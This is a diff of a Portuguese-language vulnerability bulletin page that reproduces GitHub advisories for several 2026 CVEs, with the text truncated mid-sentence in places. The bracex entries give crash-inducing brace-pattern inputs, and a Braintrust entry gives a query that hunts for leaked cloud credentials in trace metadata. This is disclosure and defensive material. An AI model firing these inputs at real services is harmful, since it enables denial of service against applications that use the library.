-This issue affects nimble_csv: from 0.1.0 before 1.3.1.</p><p><b>Status da tradução:</b> Pendente — original preservado (HTTP 410: {&quot;type&quot;:&quot;about:blank&quot;,&quot;title&quot;:&quot;Gone&quot;,&quot;status&quot;:410,&quot;detail&quot;:&quot;The model &#x27;nvidia/nemotron-3-nano-30b-a3b&#x27; has reached its end of life on 2026-09-01T09:00:00Z and is no longer available.&quot;}
-)</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e confirmar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-143855 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p><p><a href='https://cna.erlef.org/cves/CVE-2026-143855.html' rel='noopener noreferrer'>Referência adicional</a></p><p><a href='https://github.com/dashbitco/nimble_csv/commit/57f9346baa056dd43921c74eda23411d7068ab87' rel='noopener noreferrer'>Referência adicional</a></p><p><a href='https://github.com/dashbitco/nimble_csv/commit/ab0392469a7018e02a8fd9284e3402b6f8269659' rel='noopener noreferrer'>Referência adicional</a></p><p><a href='https://github.com/dashbitco/nimble_csv/security/advisories/GHSA-3v8g-8x3q-x59m' rel='noopener noreferrer'>Referência adicional</a></p><p><a href='https://osv.dev/vulnerability/EEF-CVE-2026-143855' rel='noopener noreferrer'>Referência adicional</a></p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-82400' rel='noopener noreferrer'>CVE-2026-82400 — OpenA2A AIM: Delegation verification does not enforce the signed expiry window (expired delegations verify as valid)</a></h3><p><b>Publicação:</b> 10/12/2026 21:32</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 8.1</p><p><b>Severidade:</b> HIGH</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ### Impact
+- Thai Son Dinh from VinSOC Labs (R&amp;D)</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e confirmar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-63480 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-82400' rel='noopener noreferrer'>CVE-2026-82400 — OpenA2A AIM: Delegation verification does not enforce the signed expiry window (expired delegations verify as valid)</a></h3><p><b>Publicação:</b> 10/12/2026 21:32</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 8.1</p><p><b>Severidade:</b> HIGH</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ### Impact
 
 `verifyDelegation` and `verifyDelegationChain` in `@opena2a/aim-sdk` verified a delegation&#x27;s Ed25519 signature, delegator-to-key identity binding, and scope narrowing, but never evaluated the delegation&#x27;s signed `expiresAt` / `createdAt` window. As a result an **expired delegation still verified as valid**, and in a chain a **child delegation could remain valid after its parent had expired**.
 
@@ -572,8 +830,7 @@ Before upgrading, callers can enforce expiry themselves after verification retur
 
 ### Credit
 
-Reported privately, following SECURITY.md, by Tymofii Pidlisnyi, Agent Passport System (agent-passport.org).</p><p><b>Status da tradução:</b> Pendente — original preservado (HTTP 410: {&quot;type&quot;:&quot;about:blank&quot;,&quot;title&quot;:&quot;Gone&quot;,&quot;status&quot;:410,&quot;detail&quot;:&quot;The model &#x27;nvidia/nemotron-3-nano-30b-a3b&#x27; has reached its end of life on 2026-09-01T09:00:00Z and is no longer available.&quot;}
-)</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e confirmar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-82400 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-85273' rel='noopener noreferrer'>CVE-2026-85273 — Braintrust: Claude Agent SDK instrumentation may record API keys in Braintrust trace metadata</a></h3><p><b>Publicação:</b> 10/12/2026 21:35</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 7.7</p><p><b>Severidade:</b> HIGH</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ### Impact
+Reported privately, following SECURITY.md, by Tymofii Pidlisnyi, Agent Passport System (agent-passport.org).</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e confirmar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-82400 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-85273' rel='noopener noreferrer'>CVE-2026-85273 — Braintrust: Claude Agent SDK instrumentation may record API keys in Braintrust trace metadata</a></h3><p><b>Publicação:</b> 10/12/2026 21:35</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 7.7</p><p><b>Severidade:</b> HIGH</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ### Impact
 
 An implementation bug in Braintrust-maintained Claude Agent SDK instrumentation caused API keys passed directly through `query({ options: { apiKey } })` to be included in Braintrust span metadata. This was not the result of a supply chain attack or a compromise of the npm package, build, or publishing process.
 
@@ -678,8 +935,7 @@ ANTHROPIC_API_KEY=&quot;...&quot; node app.js
 
 The Claude Agent SDK reads `ANTHROPIC_API_KEY` without requiring it to be passed through `options.apiKey`.
 
-#### Supply the key through `</p><p><b>Status da tradução:</b> Pendente — original preservado (HTTP 410: {&quot;type&quot;:&quot;about:blank&quot;,&quot;title&quot;:&quot;Gone&quot;,&quot;status&quot;:410,&quot;detail&quot;:&quot;The model &#x27;nvidia/nemotron-3-nano-30b-a3b&#x27; has reached its end of life on 2026-09-01T09:00:00Z and is no longer available.&quot;}
-)</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e confirmar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-85273 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-85276' rel='noopener noreferrer'>CVE-2026-85276 — Braintrust: LiteLLM instrumentation may record provider credentials in Braintrust trace metadata</a></h3><p><b>Publicação:</b> 10/12/2026 21:36</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 7.7</p><p><b>Severidade:</b> HIGH</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ### Impact
+#### Supply the key through `</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e confirmar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-85273 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-85276' rel='noopener noreferrer'>CVE-2026-85276 — Braintrust: LiteLLM instrumentation may record provider credentials in Braintrust trace metadata</a></h3><p><b>Publicação:</b> 10/12/2026 21:36</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 7.7</p><p><b>Severidade:</b> HIGH</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ### Impact
 
 An implementation bug in Braintrust-maintained LiteLLM instrumentation caused most keyword arguments passed directly to instrumented LiteLLM calls to be included in Braintrust span metadata.
 
@@ -788,8 +1044,7 @@ WITH candidate_spans AS (
       metadata.azure_ad_token IS NOT NULL
       OR metadata.aws_access_key_id IS NOT NULL
       OR metadata.aws_access_key IS NOT NULL
-      OR metadata.aws_secr</p><p><b>Status da tradução:</b> Pendente — original preservado (HTTP 410: {&quot;type&quot;:&quot;about:blank&quot;,&quot;title&quot;:&quot;Gone&quot;,&quot;status&quot;:410,&quot;detail&quot;:&quot;The model &#x27;nvidia/nemotron-3-nano-30b-a3b&#x27; has reached its end of life on 2026-09-01T09:00:00Z and is no longer available.&quot;}
-)</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e confirmar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-85276 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-62358' rel='noopener noreferrer'>CVE-2026-62358 — secon-tool: Signature Verification Bypass via Unsigned CMS Message</a></h3><p><b>Publicação:</b> 10/12/2026 21:22</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 7.5</p><p><b>Severidade:</b> HIGH</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ### Impact
+      OR metadata.aws_secr</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e confirmar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-85276 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-62358' rel='noopener noreferrer'>CVE-2026-62358 — secon-tool: Signature Verification Bypass via Unsigned CMS Message</a></h3><p><b>Publicação:</b> 10/12/2026 21:22</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 7.5</p><p><b>Severidade:</b> HIGH</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ### Impact
 A signature‑verification bypass accepts unsigned CMS messages as genuine.
 
 Who is impacted?
@@ -814,8 +1069,7 @@ What the fix does
 ### Related
 [GKV - Anlage 16 -SECON Security Schnittstelle](https://www.gkv-datenaustausch.de/media/dokumente/standards_und_normen/technische_spezifikationen/Anlage_16_-_Security_Schnittstelle.pdf)
 
-Machine Spirits Advisory MS-SECON-d8f902 https://machinespirits.com/advisory/d8f902/</p><p><b>Status da tradução:</b> Pendente — original preservado (HTTP 410: {&quot;type&quot;:&quot;about:blank&quot;,&quot;title&quot;:&quot;Gone&quot;,&quot;status&quot;:410,&quot;detail&quot;:&quot;The model &#x27;nvidia/nemotron-3-nano-30b-a3b&#x27; has reached its end of life on 2026-09-01T09:00:00Z and is no longer available.&quot;}
-)</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e confirmar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-62358 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-62980' rel='noopener noreferrer'>CVE-2026-62980 — Bracex: Denial of Service via Uncontrolled Recursion When Gathering Literals</a></h3><p><b>Publicação:</b> 10/12/2026 21:28</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 7.5</p><p><b>Severidade:</b> HIGH</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ### Summary
+Machine Spirits Advisory MS-SECON-d8f902 https://machinespirits.com/advisory/d8f902/</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e confirmar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-62358 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-62980' rel='noopener noreferrer'>CVE-2026-62980 — Bracex: Denial of Service via Uncontrolled Recursion When Gathering Literals</a></h3><p><b>Publicação:</b> 10/12/2026 21:28</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 7.5</p><p><b>Severidade:</b> HIGH</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ### Summary
 
 `bracex` expands a brace pattern such as `a{1,2}b` into a list of strings (`[&#x27;a1b&#x27;, &#x27;a2b&#x27;]`). The library provides a `limit` option (default `1000`) that controls expansion, including the documented ability to disable it with `limit=0`.
 
@@ -881,8 +1135,7 @@ def test_brace_free_string_returns_itself():
 
 The impact is denial of service. Confidentiality and integrity are not affected.
 
-Since `bracex` is a library, the issue affects any application that passes attacker-controlled input to `expand` or `iexpand`, including glob patterns (directly or via libraries built on `bracex`), file names, configuration values, and request fields. The payload mentioned in this report should fit into any common request size limit. This is the lowest-effort case in the family of reports because it needs no special characters at all, only length.</p><p><b>Status da tradução:</b> Pendente — original preservado (HTTP 410: {&quot;type&quot;:&quot;about:blank&quot;,&quot;title&quot;:&quot;Gone&quot;,&quot;status&quot;:410,&quot;detail&quot;:&quot;The model &#x27;nvidia/nemotron-3-nano-30b-a3b&#x27; has reached its end of life on 2026-09-01T09:00:00Z and is no longer available.&quot;}
-)</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e confirmar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-62980 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-62981' rel='noopener noreferrer'>CVE-2026-62981 — Bracex: Denial of Service via Omission of Empty Comma-Slot Counting</a></h3><p><b>Publicação:</b> 10/12/2026 21:29</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 7.5</p><p><b>Severidade:</b> HIGH</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ### Summary
+Since `bracex` is a library, the issue affects any application that passes attacker-controlled input to `expand` or `iexpand`, including glob patterns (directly or via libraries built on `bracex`), file names, configuration values, and request fields. The payload mentioned in this report should fit into any common request size limit. This is the lowest-effort case in the family of reports because it needs no special characters at all, only length.</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e confirmar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-62980 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-62981' rel='noopener noreferrer'>CVE-2026-62981 — Bracex: Denial of Service via Omission of Empty Comma-Slot Counting</a></h3><p><b>Publicação:</b> 10/12/2026 21:29</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 7.5</p><p><b>Severidade:</b> HIGH</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ### Summary
 
 `bracex` expands a brace pattern such as `a{1,2}b` into a list of strings (`[&#x27;a1b&#x27;, &#x27;a2b&#x27;]`). The library provides a `limit` option (default `1000`) that controls expansion, including the documented ability to disable it with `limit=0`.
 
@@ -930,8 +1183,7 @@ A large number of slots constructs a chain nested as deep as the slot count. Rea
 Because empty slots are uncounted, `limit` does not apply here. The crash occurs at any `limit`, including the default and `limit=1`. The number of commas required scales inversely with the size of the C stack available to the thread that performs the expansion:
 
 - Tested on a glibc-based Linux system where the main thread stack defaults to 8 MiB (reported by `ulimit -s` as `8192`) `bracex.expand(&#x27;{&#x27; + &#x27;,&#x27;*500000 + &#x27;}&#x27;)` overflows it and produces a segmentation fault.
-- The threshold falls in proportion to a smaller stack. The PoC configures a 256 KiB thread stack with `threading.stack_size(256*1024)`, under wh</p><p><b>Status da tradução:</b> Pendente — original preservado (HTTP 410: {&quot;type&quot;:&quot;about:blank&quot;,&quot;title&quot;:&quot;Gone&quot;,&quot;status&quot;:410,&quot;detail&quot;:&quot;The model &#x27;nvidia/nemotron-3-nano-30b-a3b&#x27; has reached its end of life on 2026-09-01T09:00:00Z and is no longer available.&quot;}
-)</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e confirmar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-62981 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-63185' rel='noopener noreferrer'>CVE-2026-63185 — Bracex: Denial of Service via Exponential-Time Backtracking on Unbalanced Braces</a></h3><p><b>Publicação:</b> 10/12/2026 21:33</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 7.5</p><p><b>Severidade:</b> HIGH</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ### Summary
+- The threshold falls in proportion to a smaller stack. The PoC configures a 256 KiB thread stack with `threading.stack_size(256*1024)`, under wh</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e confirmar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-62981 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-63185' rel='noopener noreferrer'>CVE-2026-63185 — Bracex: Denial of Service via Exponential-Time Backtracking on Unbalanced Braces</a></h3><p><b>Publicação:</b> 10/12/2026 21:33</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 7.5</p><p><b>Severidade:</b> HIGH</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ### Summary
 
 `bracex` expands a brace pattern such as `a{1,2}b` into a list of strings (`[&#x27;a1b&#x27;, &#x27;a2b&#x27;]`). The library provides a `limit` option (default `1000`) that controls expansion, including the documented ability to disable it with `limit=0`.
 
@@ -1007,8 +1259,7 @@ On `bracex==2.6` (CPython 3.14.6), the test fails: parsing `&#x27;{&#x27; * 16` 
 
 The impact is denial of service. Confidentiality and integrity are not affected.
 
-Since `bracex` is a library, the issue affects any application that passes attacker-controlled input to `expand` or `iexpand`, including glob patterns (directly or via libraries built on `bracex`), file names, configuration values, and request fields. The payload mentioned in this report should fit into any common request size limit: a single ~30-byte request can pin a CPU</p><p><b>Status da tradução:</b> Pendente — original preservado (HTTP 410: {&quot;type&quot;:&quot;about:blank&quot;,&quot;title&quot;:&quot;Gone&quot;,&quot;status&quot;:410,&quot;detail&quot;:&quot;The model &#x27;nvidia/nemotron-3-nano-30b-a3b&#x27; has reached its end of life on 2026-09-01T09:00:00Z and is no longer available.&quot;}
-)</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e confirmar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-63185 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-81191' rel='noopener noreferrer'>CVE-2026-81191 — Micronaut gRPC JSON proxy aggregates unbounded server-streaming responses into memory</a></h3><p><b>Publicação:</b> 10/12/2026 21:26</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 7.5</p><p><b>Severidade:</b> HIGH</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ### Summary
+Since `bracex` is a library, the issue affects any application that passes attacker-controlled input to `expand` or `iexpand`, including glob patterns (directly or via libraries built on `bracex`), file names, configuration values, and request fields. The payload mentioned in this report should fit into any common request size limit: a single ~30-byte request can pin a CPU </p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e confirmar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-63185 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-81191' rel='noopener noreferrer'>CVE-2026-81191 — Micronaut gRPC JSON proxy aggregates unbounded server-streaming responses into memory</a></h3><p><b>Publicação:</b> 10/12/2026 21:26</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 7.5</p><p><b>Severidade:</b> HIGH</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ### Summary
 The JSON-to-gRPC proxy in `protobuff-json-support` can aggregate an unbounded server-streaming response in memory. A request to an exposed streaming method is collected into a `List&lt;Message&gt;`, then converted into a second list of JSON strings and one joined JSON array before the HTTP response is returned. An attacker who can reach the proxy and invoke a method that emits many or large messages can drive the serving JVM into heap exhaustion.
 
 ### Details
@@ -1033,8 +1284,7 @@ A remote unauthenticated HTTP client can exploit this when a Micronaut applicati
 ### Suggested fix
 ```001-fix.diff
 --- a/protobuff-json-support/src/main/java/io/micronaut/protobuf/json/grpc/GrpcProxyService.java
-+++ b/protobuff-json-support/src/main/java/io/micronaut/protobuf/json/grpc/GrpcPr</p><p><b>Status da tradução:</b> Pendente — original preservado (HTTP 410: {&quot;type&quot;:&quot;about:blank&quot;,&quot;title&quot;:&quot;Gone&quot;,&quot;status&quot;:410,&quot;detail&quot;:&quot;The model &#x27;nvidia/nemotron-3-nano-30b-a3b&#x27; has reached its end of life on 2026-09-01T09:00:00Z and is no longer available.&quot;}
-)</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e confirmar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-81191 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-126835' rel='noopener noreferrer'>CVE-2026-126835 — MongoDB Node.js Driver: OIDC ENVIRONMENT confusion bypasses ALLOWED_HOSTS and leaks human-callback bearer tokens</a></h3><p><b>Publicação:</b> 10/12/2026 20:11</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 6.5</p><p><b>Severidade:</b> MEDIUM</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ### Impact
++++ b/protobuff-json-support/src/main/java/io/micronaut/protobuf/json/grpc/GrpcPr</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e confirmar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-81191 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-126835' rel='noopener noreferrer'>CVE-2026-126835 — MongoDB Node.js Driver: OIDC ENVIRONMENT confusion bypasses ALLOWED_HOSTS and leaks human-callback bearer tokens</a></h3><p><b>Publicação:</b> 10/12/2026 20:11</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 6.5</p><p><b>Severidade:</b> MEDIUM</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ### Impact
 
 Node.js applications that accept connection strings from less trusted sources (e.g., the user) may share bearer tokens with the domain specified in the connection string, even if that domain is not allowed to receive these tokens.
 
@@ -1080,8 +1330,7 @@ const client = new MongoClient(uri, {
 
 ### Resources
 
-- https://jira.mongodb.org/browse/NODE-7887</p><p><b>Status da tradução:</b> Pendente — original preservado (HTTP 410: {&quot;type&quot;:&quot;about:blank&quot;,&quot;title&quot;:&quot;Gone&quot;,&quot;status&quot;:410,&quot;detail&quot;:&quot;The model &#x27;nvidia/nemotron-3-nano-30b-a3b&#x27; has reached its end of life on 2026-09-01T09:00:00Z and is no longer available.&quot;}
-)</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e confirmar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-126835 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-62359' rel='noopener noreferrer'>CVE-2026-62359 — secon-tool: Sender Impersonation via Certificate Issuer Validation Gap</a></h3><p><b>Publicação:</b> 10/12/2026 21:23</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 6.5</p><p><b>Severidade:</b> MEDIUM</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ### Impact
+- https://jira.mongodb.org/browse/NODE-7887</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e confirmar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-126835 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-62359' rel='noopener noreferrer'>CVE-2026-62359 — secon-tool: Sender Impersonation via Certificate Issuer Validation Gap</a></h3><p><b>Publicação:</b> 10/12/2026 21:23</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 6.5</p><p><b>Severidade:</b> MEDIUM</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ### Impact
 
 Certificate‑issuer validation gap leading to sender impersonation.
 
@@ -1103,16 +1352,7 @@ Audit the keystore that secon-tool uses as its directory and remove any non-CA (
 ### Related
 [GKV - Anlage 16 -SECON Security Schnittstelle](https://www.gkv-datenaustausch.de/media/dokumente/standards_und_normen/technische_spezifikationen/Anlage_16_-_Security_Schnittstelle.pdf)
 
-Machine Spirits Advisory MS-SECON-1f6bd9 https://machinespirits.com/advisory/1f6bd9/</p><p><b>Status da tradução:</b> Pendente — original preservado (HTTP 410: {&quot;type&quot;:&quot;about:blank&quot;,&quot;title&quot;:&quot;Gone&quot;,&quot;status&quot;:410,&quot;detail&quot;:&quot;The model &#x27;nvidia/nemotron-3-nano-30b-a3b&#x27; has reached its end of life on 2026-09-01T09:00:00Z and is no longer available.&quot;}
